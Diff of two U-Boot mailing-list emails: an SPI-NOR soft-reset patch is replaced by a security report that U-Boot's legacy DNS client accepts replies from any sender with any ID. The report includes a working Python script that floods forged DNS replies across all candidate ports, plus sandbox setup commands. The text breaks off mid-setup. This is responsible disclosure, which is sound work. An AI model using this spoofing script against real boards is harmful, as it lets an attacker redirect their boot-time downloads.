@@ -1,165 +1,138 @@
-Received: from smtp3.osuosl.org (smtp3.osuosl.org [140.211.166.136])
+Received: from smtp1.osuosl.org (smtp1.osuosl.org [140.211.166.138])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id C2ABA606A31F
-	for <u-boot@archiver.kernel.org>; Tue, 29 Dec 2026 14:25:25 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 9305F606A31F
+	for <u-boot@archiver.kernel.org>; Tue, 29 Dec 2026 14:25:27 +0000 (UTC)
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=lists.u-boot-project.org header.i=@lists.u-boot-project.org header.a=rsa-sha256 header.s=default header.b=y2dfOTZ7;
-	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=auttqev+
+	dkim=pass (2048-bit key) header.d=lists.u-boot-project.org header.i=@lists.u-boot-project.org header.a=rsa-sha256 header.s=default header.b=RuYyBs20;
+	dkim=pass (1024-bit key, unprotected) header.d=certik.com header.i=@certik.com header.a=rsa-sha256 header.s=google header.b=YJiKT7cT
 Received: from localhost (localhost [127.0.0.1])
-	by smtp3.osuosl.org (Postfix) with ESMTP id A0B5B60720;
-	Tue, 29 Dec 2026 14:25:25 +0000 (UTC)
+	by smtp1.osuosl.org (Postfix) with ESMTP id 6C09680DC6;
+	Tue, 29 Dec 2026 14:25:27 +0000 (UTC)
 X-Virus-Scanned: amavis at osuosl.org
-Received: from smtp3.osuosl.org ([127.0.0.1])
- by localhost (smtp3.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
- id FjzSCGrbk6c4; Tue, 29 Dec 2026 14:25:25 +0000 (UTC)
-ARC-Filter: OpenARC Filter v1.3.3 smtp3.osuosl.org D1F6A6071A
-Authentication-Results: smtp3.osuosl.org; arc=none smtp.remote-ip=140.211.166.142
-ARC-Seal: i=1; d=osuosl.org; s=arc; a=rsa-sha256; cv=none; t=1798554325;
-	b=UxCorh44IxeDU3mbxu344dJgdQgT15261buYKbCU9tpPgjuk4/9Id2NAiWlItGda6bk7
-	 PBD9867eMtX0pTJeL2M005sZDemmul9Sj+BAfEU+smvozIHQJNDveyzhI8nJDTuxwIbM5
-	 7frriYqoctRPY/YEcJ18lvJysDIvCAcSjOeP4p/ewcAmR9aKOPGB3bz0uORBKj6TQBdzg
-	 BxIeJOYo+Nud8bqPOF1tEGvtZhTJOBPSy/zX1LRxEgYfzwXsj8lzsGgGSoifZX3jjZCpj
-	 qmKWWf77TH8ENrO1mESqDkEwznqAFrb0NQMojzusW71yFc8JYqPO8OME5KPzsUdcHwg==
+Received: from smtp1.osuosl.org ([127.0.0.1])
+ by localhost (smtp1.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
+ id do1waefcz1-d; Tue, 29 Dec 2026 14:25:26 +0000 (UTC)
+ARC-Filter: OpenARC Filter v1.3.3 smtp1.osuosl.org 6180580D59
+Authentication-Results: smtp1.osuosl.org; arc=none smtp.remote-ip=140.211.166.142
+ARC-Seal: i=1; d=osuosl.org; s=arc; a=rsa-sha256; cv=none; t=1798554326;
+	b=KbAk31H0StqcAfdcRjCf/3suEEeBiyZJBHNz27mj3Kxadbihx5XI36Q8t5kCyvpF1zN8
+	 6oKLlShbSsNZuifAgUPJ6CMUnuuo3fKeSYoIYJJS4lpwfpmHUaI1UQn0xt7cXBipns1An
+	 pRw5deGwdUbox8FxHWWss7C+I1QS+W+nYJEEf2WjjETdeoFdvRx6nmxrduw3q4pxtj6TO
+	 3uJbhVlNJCVtyCa5UIE+TyeyHQ8GzlbV51hL73v+KiQUeBM6+t+1KIE8xH0bg8uE9M2Q4
+	 Y/yrul/Xpowp/cwSqvfwPkQv5Eecvl3N8BKr1qzL7V1o6Uf65JAT/7k2vG0c+dKg6Zw==
 ARC-Message-Signature: i=1; d=osuosl.org; s=arc; a=rsa-sha256;
-	c=relaxed/relaxed; t=1798554325;
+	c=relaxed/relaxed; t=1798554326;
 	h=X-Comment:DKIM-Signature:X-Original-To:Delivered-To:Received:
 	 Received:X-Virus-Scanned:X-Spam-Flag:X-Spam-Score:X-Spam-Level:
 	 X-Spam-Status:Received:ARC-Filter:Received-SPF:Received:Received:
-	 DKIM-Signature:X-Google-DKIM-Signature:X-Forwarded-Encrypted:
-	 X-Gm-Message-State:X-Gm-Gg:X-Received:Received:From:
-	 X-Google-Original-From:Received:To:Cc:Subject:Date:Message-Id:
-	 X-Mailer:In-Reply-To:References:MIME-Version:
-	 Content-Transfer-Encoding:X-Mailman-Approved-At:X-BeenThere:
+	 DKIM-Signature:X-Google-DKIM-Signature:X-Gm-Message-State:X-Gm-Gg:
+	 X-Received:Received:MIME-Version:From:Date:X-Gm-Features:Message-ID:
+	 Subject:To:Cc:Content-Type:X-Mailman-Approved-At:X-BeenThere:
 	 X-Mailman-Version:Precedence:List-Id:List-Unsubscribe:List-Archive:
 	 List-Post:List-Help:List-Subscribe:Errors-To;
-	bh=f5QOh5b78qhapCTBvA8rFXgVYLR7PsOVQLrEzzfFJr4=;
-	b=nSFiGeIhAG+Dw66sR8CI4SSa/yC3LMOtNokJZFlEHYF+RNgY3sHgtvRzO7T2JvHEBlAQ
-	 P0GUWgcY++AgJztaStMAESwa3Y0+lPEwPTguhR7QJzTxp18hLHPVRv0mgCy0ootAOJAzN
-	 xGUt2F/QL1nSPlI4ZDv3q4iXkCVSNjPqJTBAIL3SqM+jYqUJI5eU6OeR5YvKMBhNzgv56
-	 pB5mgz2BojbEsXy7IWuI/VW26I7YJLzPF7VQsbSWrxjWOKyU66mci+/Bioa595MbG9W+j
-	 iQXpp6wR/Qsdf6Q6AXfiQtSXUdndBZfCWmiJQEdzbgx2nidqbHt6ZdiUyM6M+YN5omQ==
-ARC-Authentication-Results: i=1; smtp3.osuosl.org; 
-	dmarc=pass header.from=gmail.com;
-	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=auttqev+;
+	bh=E0cSV08V0WWpY+92kmqFWze6tcytAGVNce1EvchA1gQ=;
+	b=H1Bz5HlFwb+berpbvrvuiyxf2I7AfUP+Dp9G31dgSKNYWOAfu9m8ZQ1JOixRlFLawaxy
+	 97YkYvW8t949sV5X24vkmAJbPczjpA0jDoh0t62pG32bDZTjIGnloLhZNRgp7NL/MbEwq
+	 9iSstd//Edovht35GRqJhsKMiWx6oYHCtyeJfq8hzPpEiBlwQaFC53nVxQgMjkXv+lDoP
+	 kzkTOGeabWsyBD7E7A9x/hwfpKugtlhGnDnsomyICsZeqZX3e9mo+489sSux3P7N5OdWt
+	 kaAHc90vWsz/RdBUb49a5s2Sz25gnTsMyl3cHe3lXDlq9CHod0EvJfdIusqiMcfY8WA==
+ARC-Authentication-Results: i=1; smtp1.osuosl.org; 
+	dmarc=pass header.from=certik.com;
+	dkim=pass header.d=certik.com header.i=@certik.com header.a=rsa-sha256 header.s=google header.b=YJiKT7cT;
 	arc=none smtp.remote-ip=140.211.166.142
 X-Comment: SPF check N/A for local connections - client-ip=140.211.166.142; helo=lists1.osuosl.org; envelope-from=u-boot-bounces@lists.u-boot-project.org; receiver=<UNKNOWN> 
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-	d=lists.u-boot-project.org; s=default; t=1798554324;
-	bh=f5QOh5b78qhapCTBvA8rFXgVYLR7PsOVQLrEzzfFJr4=;
-	h=From:To:Cc:Subject:Date:In-Reply-To:References:List-Id:
-	 List-Unsubscribe:List-Archive:List-Post:List-Help:List-Subscribe:
-	 From;
-	b=y2dfOTZ7jVeTsqgn5jyZtZU+GYicOy5ZcLgtLFXtkeP16HpLhXtusqQpbOjatVpHZ
-	 qrEqZczjh7b7KfMBKox1bFqIrMNTKtUvQzdrHhNrnL2AGQq9dL9MZKN5FARGZcurIT
-	 cdezG7kgNuR5iDMc2aSOovwSbW0qXXEwAgrBNO5OnTl9VyIJ4hYLag3zhE3FtSst+4
-	 BR8hDG0KagpFX2obwf/lGxDuM4Qn4DfCodzj9cXKo5PcBBM2Bhog8HTgEuZiDqJ8QS
-	 +HwybynTvzGBqdC6CNQcSAB77CwaykAhFQT/suPsCuzMZvnim+rK4cGniGlZaWbV+B
-	 y7fBV34DCuQ5g==
+	d=lists.u-boot-project.org; s=default; t=1798554326;
+	bh=E0cSV08V0WWpY+92kmqFWze6tcytAGVNce1EvchA1gQ=;
+	h=From:Date:Subject:To:Cc:List-Id:List-Unsubscribe:List-Archive:
+	 List-Post:List-Help:List-Subscribe:From;
+	b=RuYyBs20AKqVwbbwdpRKoLnR3/tzQSNVM9ZwipGdIeOeAePY/B3Q1g0QDID3ckfir
+	 EtbRGfHNaj0y2j5hzNV5cz5ZSJbCbFqh9JBBbBtet43ETx47eopB8l2rBvW/sivupy
+	 pP7c/YOHf4c0K7jUfPFpL142mUIvpcJ6vBvyDsaFa9K2BITiLc6x4jnkuK9tIA7znw
+	 4y8knY92QmmznuRnKgtOsqGwhNzo4TC7TeDzugc7V59XDqwVm/VtZSscujR7uPP1tX
+	 G+gIwvtbfwL2tKohrb0r3wUgbRqkvL6iqebuuIdQuQOsCFh1t/0CC564SIgzkLaCPg
+	 Od+SiGGOpZgpA==
 Received: from lists1.osuosl.org (lists1.osuosl.org [140.211.166.142])
-	by smtp3.osuosl.org (Postfix) with ESMTP id D1F6A6071A;
-	Tue, 29 Dec 2026 14:25:24 +0000 (UTC)
-Received: from smtp3.osuosl.org (smtp3.osuosl.org [140.211.166.136])
- by lists1.osuosl.org (Postfix) with ESMTP id E5FD3DB4
- for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 08:13:23 +0000 (UTC)
+	by smtp1.osuosl.org (Postfix) with ESMTP id 6180580D59;
+	Tue, 29 Dec 2026 14:25:26 +0000 (UTC)
+Received: from smtp1.osuosl.org (smtp1.osuosl.org [140.211.166.138])
+ by lists1.osuosl.org (Postfix) with ESMTP id E0DBC3D9
+ for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 08:24:19 +0000 (UTC)
 Received: from localhost (localhost [127.0.0.1])
- by smtp3.osuosl.org (Postfix) with ESMTP id CC71060672
- for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 08:13:23 +0000 (UTC)
+ by smtp1.osuosl.org (Postfix) with ESMTP id BBFF080883
+ for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 08:24:19 +0000 (UTC)
 X-Virus-Scanned: amavis at osuosl.org
-Received: from smtp3.osuosl.org ([127.0.0.1])
- by localhost (smtp3.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
- id DSqtr-i2mbMX for <u-boot@lists.u-boot-project.org>;
- Tue, 29 Dec 2026 08:13:23 +0000 (UTC)
-ARC-Filter: OpenARC Filter v1.3.3 smtp3.osuosl.org 3D15760629
-Authentication-Results: smtp3.osuosl.org;
- arc=none smtp.remote-ip="2607:f8b0:4864:20::42a"
+Received: from smtp1.osuosl.org ([127.0.0.1])
+ by localhost (smtp1.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
+ id vigtX7kPH0Ul for <u-boot@lists.u-boot-project.org>;
+ Tue, 29 Dec 2026 08:24:18 +0000 (UTC)
+ARC-Filter: OpenARC Filter v1.3.3 smtp1.osuosl.org 1C5C5808A6
+Authentication-Results: smtp1.osuosl.org; arc=pass header.oldest-pass=0
+ smtp.remote-ip="2607:f8b0:4864:20::e35"
 Received-SPF: Pass (mailfrom) identity=mailfrom;
- client-ip=2607:f8b0:4864:20::42a; helo=mail-pf1-x42a.google.com;
- envelope-from=linchengming884@gmail.com; receiver=<UNKNOWN> 
-Authentication-Results: smtp3.osuosl.org;
- dmarc=pass (p=none dis=none) header.from=gmail.com
-Authentication-Results: smtp3.osuosl.org;
- dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com
- header.a=rsa-sha256 header.s=20260707 header.b=auttqev+
-Received: from mail-pf1-x42a.google.com (mail-pf1-x42a.google.com
- [IPv6:2607:f8b0:4864:20::42a])
- by smtp3.osuosl.org (Postfix) with ESMTPS id 3D15760629
- for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 08:13:20 +0000 (UTC)
-Received: by mail-pf1-x42a.google.com with SMTP id
- d2e1a72fcca58-8f2468a852dso2560915b3a.3
- for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 00:13:20 -0800 (PST)
+ client-ip=2607:f8b0:4864:20::e35; helo=mail-vs1-xe35.google.com;
+ envelope-from=dickson.wu@certik.com; receiver=<UNKNOWN> 
+Authentication-Results: smtp1.osuosl.org;
+ dmarc=pass (p=reject dis=none) header.from=certik.com
+Authentication-Results: smtp1.osuosl.org; dkim=pass (1024-bit key,
+ unprotected) header.d=certik.com header.i=@certik.com header.a=rsa-sha256
+ header.s=google header.b=YJiKT7cT
+Received: from mail-vs1-xe35.google.com (mail-vs1-xe35.google.com
+ [IPv6:2607:f8b0:4864:20::e35])
+ by smtp1.osuosl.org (Postfix) with ESMTPS id 1C5C5808A6
+ for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 08:24:17 +0000 (UTC)
+Received: by mail-vs1-xe35.google.com with SMTP id
+ ada2fe7eead31-7dd7535c137so1530612137.1
+ for <u-boot@lists.u-boot-project.org>; Tue, 29 Dec 2026 00:24:17 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
- d=gmail.com; s=20260707; t=1798532000; x=1799136800;
+ d=certik.com; s=google; t=1798532656; x=1799137456;
  darn=lists.u-boot-project.org; 
- h=content-transfer-encoding:mime-version:references:in-reply-to
- :message-id:date:subject:cc:to:from:from:to:cc:subject:date
- :message-id:reply-to:content-type;
- bh=f5QOh5b78qhapCTBvA8rFXgVYLR7PsOVQLrEzzfFJr4=;
- b=auttqev+Fgy6oGiXadhiCBSqeTsjMvjmIM0yvtuhf8JgeWUkRyBNtLWOqfAJQI2SRW
- JPjaiIsh8xT07ZdHo+TLNFCDYXzr5X+4uA66ryjSCzB5nHAtqiph+JB1PQ/OrOp5crej
- HXA02eUJys8ggD7o7Fx0cCGn8ew2EItjd+LgHQD8Puc0OytBcsrnPMdgLxmiTHEprP1F
- BwzgOnpUKzOYaIfbdKFNHh0iiQV+YuzpOSBnIw4yP6RSD+Jru+MH1+cY+P/GIJ/ew0gP
- Q8aiLcGOzAOEvTXvOhAHdpLoclfLaYj14LT62lmNweqljittuvUPvwNB/yTIibIJp5bh
- ot5Q==
-X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
- d=1e100.net; s=20260707; t=1798532000; x=1799136800;
- h=content-transfer-encoding:mime-version:references:in-reply-to
- :message-id:date:subject:cc:to:from:x-gm-gg:x-gm-message-state:from
+ h=content-type:cc:to:subject:message-id:date:from:mime-version:from
  :to:cc:subject:date:message-id:reply-to:content-type;
- bh=f5QOh5b78qhapCTBvA8rFXgVYLR7PsOVQLrEzzfFJr4=;
- b=vxHgugit1TSwJA8K9elQpIZzXY+m+xUm0JiMpm/Sojftl9VReq4aCiUUyVfRWDRKnU
- kImmRXiOO3M/sf4s/OtsfGp42z9o3rzx9vQxqGNkt+iCwQQgwRwiNQMWb5Bh9GeTIk3L
- A0BTn5MUxfapwXjYZfd8DbOYTtEVGA0/pn42sHDwI8PiW3/Bo7nfmZzdkdnUju2es60o
- O3ImQ1w0XB+hwXZyUBQ5JA0VNqMThN8QeqL9weoWK6mofibxSL8pruk91Vw9MfJyCUaw
- GDUrbadoxfJIGVBvb/kb5t8qUXFJPWMRfi20IgBDixkudSmUfecXS1ZL+iZvQiuR6fyN
- MO1Q==
-X-Forwarded-Encrypted: i=1;
- AL+hErGyfNCxbJGifyeiTdo1ZN5+rrtSsME3ZFpSVuqXphpx7qmvri7ivVbyskvKhYkO+E0+JZ0XXro=@lists.u-boot-project.org
-X-Gm-Message-State: AB4q+uE/4OUapuw4SY7IyZFCYOiF+72UkUJHRLon3Q2b/+BWNVdriZof
- cNapi91LmBQlxCSBw97vKSQdbQeYyMnBkMuU9chNWKlJsrgIbEZeLGEj
-X-Gm-Gg: AZFdTZcBMQWkxhtzHGkKteJObRZmHlLOeqox1VkGkiIp+p2K3hZJNsEYyucSPUXHDQH
- NE0Ueq9R8T5yYWQ/8Yqw/X9SzOtCYxrKqapKKcqfORCAqrXc7Fe7GGS97npYMBWw/IhV6YaXyVo
- 5Vz6Dgpk8uAXgEDmgWkt2Uv5zCGd70Tt8Dly4N/S3ox8EQYYfzR48FokS9cVz5wnn8I3wh17Ke9
- DwOWeBx1zq/tmODPA53yW7JAPs32To3Ll/IF08n+uCUWsIDSO0Ixpkk0M++F4qJZyPJVF/MoTqO
- Qj6JgAEffNYVUENjSrAlCMSlJI/qaV8oQYv+IsVK54p5NdD1o1QkxUtDkduKZvRv1H3PvYcM7It
- 7mvLjEDNS/zbBkSbFrVuqlyHoJIjTAVeycBzXZ8f0gZ0aYhdR79fSzD0qrMAKzDtyh+4Pj1CaqS
- j5xRbEfFk+hm2uEEzPfKQkMIwV1c54K0spGMx5nh5+ri01f8OlPcIIBKhUVFCwQGXoSIpFS17qg
- gjhyAoe2PNXQ/bJDukb65G+bRSr8CUu7MebgxusQ+YNfs21BHTcUkJpFLczD93CQHr2ZCE5vHb4
- akzHAj3cxBrc041uGBBaFAU2DPy93pISL44Bh0vHBWHLXHHHIx+u84/95PeWuD+CWoojtHSJKoG
- jHC/b+nkyN+pc2BTo
-X-Received: by 2002:a05:6a00:288c:b0:8e3:5b2:6d6c with SMTP id
- d2e1a72fcca58-8f274db0694mr18497594b3a.19.1798531999916; 
- Tue, 29 Dec 2026 00:13:19 -0800 (PST)
-Received: from twhmp6px (mxsmtp211.mxic.com.tw. [211.75.127.162])
- by smtp.gmail.com with ESMTPSA id
- d2e1a72fcca58-8f24626801bsm22000797b3a.31.2026.12.29.00.13.18
- (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
- Tue, 29 Dec 2026 00:13:19 -0800 (PST)
-From: Cheng Ming Lin <linchengming884@gmail.com>
-X-Google-Original-From: Cheng Ming Lin <chengminglin@mxic.com.tw>
-Received: from hqs-appsw-a2o.mp600.macronix.com (unknown [172.17.236.67])
- by twhmp6px (Postfix) with ESMTPS id 083BD4163B74;
- Tue, 29 Dec 2026 16:13:17 +0800 (CST)
-To: Vignesh R <vigneshr@ti.com>,
- Takahiro Kuwano <takahiro.kuwano@infineon.com>,
- u-boot@lists.u-boot-project.org
-Cc: Tom Rini <trini@konsulko.com>,
- Bastien Curutchet <bastien.curutchet@bootlin.com>,
- Maxime Chevallier <maxime.chevallier@bootlin.com>,
- =?UTF-8?q?Miqu=C3=A8l=20Raynal?= <miquel.raynal@bootlin.com>,
- Alvin Zhou <alvinzhou@mxic.com.tw>,
- Cheng Ming Lin <chengminglin@mxic.com.tw>
-Subject: [PATCH 2/5] mtd: spi-nor: Check the protocol in use, not the ID flag,
- for 8D-8D-8D
-Date: Tue, 29 Dec 2026 16:12:36 +0800
-Message-Id: <20261229081239.2695753-3-chengminglin@mxic.com.tw>
-X-Mailer: git-send-email 2.25.1
-In-Reply-To: <20261229081239.2695753-1-chengminglin@mxic.com.tw>
-References: <20261229081239.2695753-1-chengminglin@mxic.com.tw>
+ bh=E0cSV08V0WWpY+92kmqFWze6tcytAGVNce1EvchA1gQ=;
+ b=YJiKT7cTiYIwEKhIblMl8DSOFIHt0WuEGT7uI+o4sSyrl1hGOh13UPyNVBUMmkE16/
+ hFcX47qxvYkhAJPDHFs/DXmhZWt7QdZudqbpCDD+jYfd9x4p4CmdfTRHczGcKFMar2Ct
+ gF/l56H5Aljcyf6jn5QMbdp5IMm029xW6BmkM=
+X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+ d=1e100.net; s=20260707; t=1798532656; x=1799137456;
+ h=content-type:cc:to:subject:message-id:date:from:mime-version
+ :x-gm-gg:x-gm-message-state:from:to:cc:subject:date:message-id
+ :reply-to:content-type;
+ bh=E0cSV08V0WWpY+92kmqFWze6tcytAGVNce1EvchA1gQ=;
+ b=oji5DjDn3yq7u/uy1xWwf2LzyMvqwIsWeipTcG+N2NgUhwx3aGyGBtkevRiDFMR1rB
+ tLo1N3bR65bAQC5/Avx/Mp1hyI2e/JRaEgYykMdizyznWEdIDwvISr0PzHpkkombVbKZ
+ x84U4m18/D9+8loEPPk6Thpa1v437WP/Ush9q9drT84vsRvcSriik3X9a3HdvzGAs5Wi
+ XTHdzL71e889iVA9MJTCHaIU05aYuHOYLKj3KD3ngO7jMq4LV8VbQhLd2YQJYCvi4e0z
+ QaDX/vY0v7F36oSDQOSt/KiqcCzpvs4p2apQqDQs2O7pn13ljbT/URJ3qs3PjpI5cA2f
+ gwyg==
+X-Gm-Message-State: AB4q+uFl9/MTjcFM2uzGn8lIMd6gdqYBg6FQo9obq8RBPHyTx85hMvR4
+ dBgIvheu/H8bJr7TUkt+9HNo/Q51tM/Hwfjq/qUCxvyTMpVxLhoj7dVVLre+z12A3hNJ4OnIvrm
+ xRMTjrYuKRQOa/EAWhfgZlzKpHnasTPjSgtXbZmGIGMlt+VM7SKOHJSMjxQ==
+X-Gm-Gg: AZFdTZeYRXxkAFnBSPRgtAbEn0pO7SF5/obt8GiRvpME97PQ6W1lMYYl5R35XqA8yXf
+ VvGRCxlRDhlDnV7Jpuhhz8W/wxPJIoenpMOOxj2YsPYJbW0VM7Ww/A2bUw1qwIaA5/Um50KIB3h
+ pebz+7ix4x3h+GJWxzb4Em/irl+4SH41kTjkKrW6zC9pZ5cYQJg2P5hP7vs76NiofunHjQYhIe5
+ M0hkjnWLe00lBVE28fmRn0cPUQe2bUlhYm/ALzrVXUsYl3fDT139tRUett3iQR2ye6lJPY+bJ9L
+ Qd1aKgBxPvRJ0BMWmlG84ybN+/tplMH+m5i/K5JAkCHN4kVP3q7irVG4VTTP+yBpV3lafqu1kGE
+ 0sDUYAHOBW6OwxX5xLWIFTe5NcVyW2TDe+EMnWSXByU25PMCMUETeKJ1JFw/2ZE+B9BPCpUpxm2
+ bV9h4zQFUrXMLDzR0JAqoknCKSkoLXBJlZbLSlcsnHAYzj5vB1yOg0JbdRXbcidAv1s03FBR6Or
+ zP1PHRqVweKAmnwJY7r9qrP5+ghO2nlc+GTLZCn4cebQMSOQijNYH2d7Dw=
+X-Received: by 2002:a05:6102:d89:b0:7dd:8841:b726 with SMTP id
+ ada2fe7eead31-7ddbffbbc6dmr5561086137.19.1798532656181; Tue, 29 Dec 2026
+ 00:24:16 -0800 (PST)
+Received: from 101988054943 named unknown by gmailapi.google.com with
+ HTTPREST; Tue, 29 Dec 2026 03:24:14 -0500
 X-Archived-By: <archiver.kernel.org>
 MIME-Version: 1.0
-Content-Transfer-Encoding: 8bit
+From: Dickson Wu <dickson.wu@certik.com>
+Date: Tue, 29 Dec 2026 03:24:14 -0500
+X-Gm-Features: Aa3M54r8GmJOFkbIA0Pkg-gilXnHTZM5Wl5oAmtp9SmvRY2HodNBYEsSzeOumHk
+Message-ID: <CAFaZ9erO8kk8qvxo1Zyqp++pZGT5C8srgMmepj1-bkwYiDMffw@mail.gmail.com>
+Subject: net: dns: replies are accepted from any sender and with any ID
+To: u-boot@lists.u-boot-project.org
+Cc: trini@konsulko.com, jerome.forissier@arm.com
+Content-Type: multipart/alternative; boundary="00000000000016c9060663c184cb"
 X-Mailman-Approved-At: Tue, 29 Dec 2026 14:24:56 +0000
 X-BeenThere: u-boot@lists.u-boot-project.org
 X-Mailman-Version: 2.1.30
@@ -170,65 +143,168 @@ List-Post: <mailto:u-boot@lists.u-boot-project.org>
 List-Help: <mailto:u-boot-request@lists.u-boot-project.org?subject=help>
 List-Subscribe: <https://lists.u-boot-project.org/mailman/listinfo/u-boot>,
  <mailto:u-boot-request@lists.u-boot-project.org?subject=subscribe>
-X-Spam-Status: No, score=-16.0 required=3.0 tests=BAYES_00,DKIM_SIGNED,
-	DKIM_VALID,DKIM_VALID_AU,DKIM_VALID_EF,FREEMAIL_FORGED_FROMDOMAIN,
-	FREEMAIL_FROM,HEADER_FROM_DIFFERENT_DOMAINS,INCLUDES_CR_TRAILER,
-	INCLUDES_PATCH,MAILING_LIST_MULTI,SPF_HELO_NONE,SPF_PASS,
-	USER_AGENT_GIT autolearn=ham autolearn_force=no version=4.0.1
+X-Spam-Status: No, score=-3.0 required=3.0 tests=BAYES_00,DKIM_SIGNED,
+	DKIM_VALID,DKIM_VALID_AU,DKIM_VALID_EF,HEADER_FROM_DIFFERENT_DOMAINS,
+	HTML_MESSAGE,MAILING_LIST_MULTI,SPF_HELO_NONE,SPF_PASS autolearn=no
+	autolearn_force=no version=4.0.1
 X-Spam-Checker-Version: SpamAssassin 4.0.1 (2024-03-26) on
 	aws-us-west-2-korg-listserv-alma10-1
 
-spi_nor_remove() sends the Soft Reset sequence in 8D-8D-8D whenever the
-flash has SPI_NOR_OCTAL_DTR_READ. But the flag only says the flash can
-do 8D-8D-8D, not that it was switched to it: with a controller that
-can't do 8D-8D-8D the flash stays in 1S-1S-1S, and the reset is then
-either refused by the controller or sent in a mode the flash does not
-understand. A flash that reaches 8D-8D-8D without the flag, from the
-SFDP tables, would not be reset at all and would be handed to the next
-stage in 8D-8D-8D.
+--00000000000016c9060663c184cb
+Content-Type: text/plain; charset="UTF-8"
 
-Check reg_proto instead, which spi_nor_octal_dtr_enable() sets once the
-flash is in 8D-8D-8D.
+Hi all,
 
-For the same reason, don't send the 4-byte address mode command when
-the flash is read in 8D-8D-8D, which always uses 4-byte addresses. This
-matters for a generic flash: it has no ID flags at all, so set_4byte()
-would send it a Spansion style Bank Register Write, in 8D-8D-8D. Keep
-the flag check there too, so that nothing changes for the flashes that
-have it.
+The legacy DNS client stores the address from any DNS reply that reaches
+the right UDP port. It doesn't check who sent the reply or whether the ID
+matches the query. A host that never saw the query can decide which address
+"dns <name> <envvar>" stores, and a boot script that uses the variable then
+talks to that host's TFTP, NFS or HTTP server.
 
-Signed-off-by: Cheng Ming Lin <chengminglin@mxic.com.tw>
----
- drivers/mtd/spi/spi-nor-core.c | 9 +++++++--
- 1 file changed, 7 insertions(+), 2 deletions(-)
+This is the legacy stack only (net/dns.c). I haven't found the problem in
+the lwIP one.
 
-diff --git a/drivers/mtd/spi/spi-nor-core.c b/drivers/mtd/spi/spi-nor-core.c
-index fc50122a28a..e8a61e1f68a 100644
---- a/drivers/mtd/spi/spi-nor-core.c
-+++ b/drivers/mtd/spi/spi-nor-core.c
-@@ -2727,6 +2727,7 @@ static int spi_nor_init(struct spi_nor *nor)
- 	}
- 
- 	if (nor->addr_width == 4 &&
-+	    (nor->read_proto != SNOR_PROTO_8_8_8_DTR) &&
- 	    !(nor->info->flags & SPI_NOR_OCTAL_DTR_READ) &&
- 	    (JEDEC_MFR(nor->info) != SNOR_MFR_SPANSION) &&
- 	    !(nor->info->flags & SPI_NOR_4B_OPCODES)) {
-@@ -2807,8 +2808,12 @@ out:
- int spi_nor_remove(struct spi_nor *nor)
- {
- #ifdef CONFIG_SPI_FLASH_SOFT_RESET
--	if (nor->info->flags & SPI_NOR_OCTAL_DTR_READ &&
--	    nor->flags & SNOR_F_SOFT_RESET)
-+	/*
-+	 * spi_nor_soft_reset() is sent in 8D-8D-8D, so only use it when the
-+	 * flash was actually switched to that mode.
-+	 */
-+	if (nor->reg_proto == SNOR_PROTO_8_8_8_DTR &&
-+	    (nor->flags & SNOR_F_SOFT_RESET))
- 		return spi_nor_soft_reset(nor);
- #endif
- 
--- 
-2.25.1
+In v2027.01-rc5, net/dns.c:
 
+- line 125: dns_handler() only compares the destination port. The sender
+address, the source port and header->tid are never looked at.
+- line 63: the query ID is always the same.
+- line 45: the port is 1024 + (get_timer(0) % 0x4000), so there are 16384
+possible ports and the choice follows the time since boot.
+
+What I ran
+
+sandbox_defconfig of v2027.01-rc5, using host_lo in a container without
+network. 127.0.0.53 is the configured DNS server. 127.0.0.66 is another
+host that isn't told the port or the ID. It sends one reply with a wrong ID
+and a wrong source port to each of the 16384 ports.
+
+- Only the real server answers: its address is stored (3 of 3 runs).
+- The other host sends one reply to a wrong port, then the real server
+answers: the real address is stored (3 of 3).
+- The other host sends to all ports before the real server answers: the
+other host's address is stored (3 of 3).
+- The other host keeps sending to all ports and the real server answers
+after 30 ms: the other host's address was stored in 3 of 6 runs.
+
+The third case, to run next to the sandbox binary as root (it binds port
+53):
+
+import socket, struct, time
+
+name = b"\4boot\7example\4test\0"
+
+def reply(tid, ip):
+return (tid + struct.pack(">HHHHH", 0x8180, 1, 1, 0, 0)
++ name + struct.pack(">HH", 1, 1)
++ b"\xc0\x0c" + struct.pack(">HHIH", 1, 1, 60, 4)
++ socket.inet_aton(ip) + b"\0")
+
+dns = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+dns.bind(("127.0.0.53", 53))
+other = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+other.bind(("127.0.0.66", 4444))
+
+print("ready", flush=True)
+query, board = dns.recvfrom(2048)
+for port in range(1024, 1024 + 0x4000):
+other.sendto(reply(b"\xbe\xef", "203.0.113.66"), ("127.0.0.1", port))
+if port % 64 == 0:
+time.sleep(0.002)
+dns.sendto(reply(query[:2], "192.0.2.10"), board)
+
+And in the sandbox (u-boot -D):
+
+setenv autoload no; setenv ethact host_lo; setenv ethrotate no
+setenv ipaddr 127.0.0.1; setenv netmask 255.0.0.0
+setenv serverip 127.0.0.1; setenv dnsip 127.0.0.53
